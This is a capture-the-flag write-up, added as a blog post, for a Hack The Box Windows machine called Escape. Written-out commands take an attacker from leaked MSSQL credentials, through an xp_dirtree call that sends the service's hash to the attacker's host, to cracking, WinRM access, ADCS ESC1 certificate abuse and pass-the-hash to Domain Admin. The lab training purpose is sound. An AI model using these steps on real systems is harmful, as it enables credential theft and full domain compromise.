@@ -1,0 +1,141 @@
+---
+title: "HTB: Escape — MSSQL to Domain Admin via ADCS"
+date: "2026-04-10"
+event: "Hack The Box"
+category: ["Active Directory", "Windows", "ADCS"]
+difficulty: "Medium"
+solved: true
+tags: ["mssql", "adcs", "esc1", "silver-ticket", "windows"]
+excerpt: "Escape involves gaining initial access via MSSQL credential disclosure, then exploiting an Active Directory Certificate Services (ADCS) ESC1 misconfiguration to compromise the domain."
+published: true
+---
+
+**Box:** Escape | **OS:** Windows | **Difficulty:** Medium | **Released:** Jan 2023
+
+## Overview
+
+Escape starts with an SMB share leaking credentials for an MSSQL service account. From there, we use MSSQL's `xp_dirtree` procedure to capture a NetNTLM hash, crack it, and gain remote access. Privilege escalation involves exploiting an ADCS ESC1 vulnerability to obtain a Domain Admin certificate.
+
+## Enumeration
+
+<TerminalOutput>
+$ nmap -sC -sV -oA escape 10.10.11.202
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+88/tcp   open  kerberos-sec
+135/tcp  open  msrpc
+389/tcp  open  ldap
+445/tcp  open  microsoft-ds
+1433/tcp open  ms-sql-s      Microsoft SQL Server 2019
+5985/tcp open  http          Microsoft HTTPAPI 2.0 (WinRM)
+</TerminalOutput>
+
+Classic Active Directory ports. Port 1433 (MSSQL) is interesting.
+
+### SMB enumeration
+
+<TerminalOutput>
+$ smbclient -L \\\\10.10.11.202\\ -N
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+        Public          Disk      
+</TerminalOutput>
+
+The `Public` share is accessible without credentials.
+
+<TerminalOutput>
+$ smbclient \\\\10.10.11.202\\Public -N
+smb: \> ls
+  SQL Server Procedures.pdf
+</TerminalOutput>
+
+<Spoiler label="What's in the PDF?">
+The PDF contains a note to a new employee with sample MSSQL credentials:
+`PublicUser:GuestUserCantWrite1`
+</Spoiler>
+
+## Foothold — MSSQL xp_dirtree Hash Capture
+
+With the credentials, we authenticate to MSSQL.
+
+<TerminalOutput>
+$ impacket-mssqlclient sequel.htb/PublicUser:GuestUserCantWrite1@10.10.11.202
+SQL>
+</TerminalOutput>
+
+We can't execute commands directly, but we can use `xp_dirtree` to force the MSSQL service account to authenticate to our machine, capturing its NetNTLMv2 hash.
+
+<TerminalOutput>
+# Start responder
+$ sudo responder -I tun0
+
+# In MSSQL
+SQL> EXEC xp_dirtree '\\10.10.14.23\share', 1, 1;
+
+# Responder captures:
+sql_svc::sequel:aaaaaaa...:NetNTLMv2
+</TerminalOutput>
+
+<MitreTechnique id="T1187" />
+
+Crack with hashcat:
+
+<TerminalOutput>
+$ hashcat -m 5600 sql_svc.hash /usr/share/wordlists/rockyou.txt
+sql_svc::sequel:...:REGGIE1234ronnie
+</TerminalOutput>
+
+## Lateral Movement
+
+`sql_svc:REGGIE1234ronnie` works for WinRM.
+
+<TerminalOutput>
+$ evil-winrm -i 10.10.11.202 -u sql_svc -p REGGIE1234ronnie
+*Evil-WinRM* PS C:\Users\sql_svc>
+</TerminalOutput>
+
+Enumerating the filesystem reveals a `SQLServer\Logs` directory with credentials for `Ryan.Cooper:NuclearMosquito823`.
+
+## Privilege Escalation — ADCS ESC1
+
+<MitreTechnique id="T1649" />
+
+Enumerate ADCS with Certipy:
+
+<TerminalOutput>
+$ certipy find -u ryan.cooper@sequel.htb -p NuclearMosquito823 -dc-ip 10.10.11.202 -vulnerable
+Found vulnerable template: UserAuthentication
+  Template Name: UserAuthentication
+  Enabled: True
+  Client Authentication: True
+  Enrollee Supplies Subject: True  ← ESC1
+  Certificate Authorities: sequel-DC-CA
+</TerminalOutput>
+
+ESC1: the template allows the enrollee to supply an arbitrary Subject Alternative Name (SAN). We can request a certificate as the `Administrator` account.
+
+<TerminalOutput>
+$ certipy req -u ryan.cooper@sequel.htb -p NuclearMosquito823 -ca sequel-DC-CA -template UserAuthentication -upn administrator@sequel.htb -dc-ip 10.10.11.202
+[*] Saved certificate and private key to 'administrator.pfx'
+
+$ certipy auth -pfx administrator.pfx -dc-ip 10.10.11.202
+[*] Got hash for 'administrator@sequel.htb': aad3...:b4aed...
+</TerminalOutput>
+
+With the hash, pass-the-hash to get Domain Admin.
+
+<TerminalOutput>
+$ evil-winrm -i 10.10.11.202 -u administrator -H b4aed...
+*Evil-WinRM* PS C:\Users\Administrator> cat Desktop\root.txt
+5a9e7c...
+</TerminalOutput>
+
+## Takeaways
+
+1. **PDF/document leaks in SMB shares are common in real engagements.** Always enumerate accessible shares thoroughly.
+2. **xp_dirtree hash capture is a classic technique** that still works in modern environments.
+3. **ADCS is a massive attack surface** that's often overlooked. Certipy makes enumeration trivial. Check every AD environment for vulnerable templates.
+4. **ESC1 specifically requires the template to have "Enrollee Supplies Subject" enabled** — a misconfiguration that exists in many orgs running default AD CS configurations.
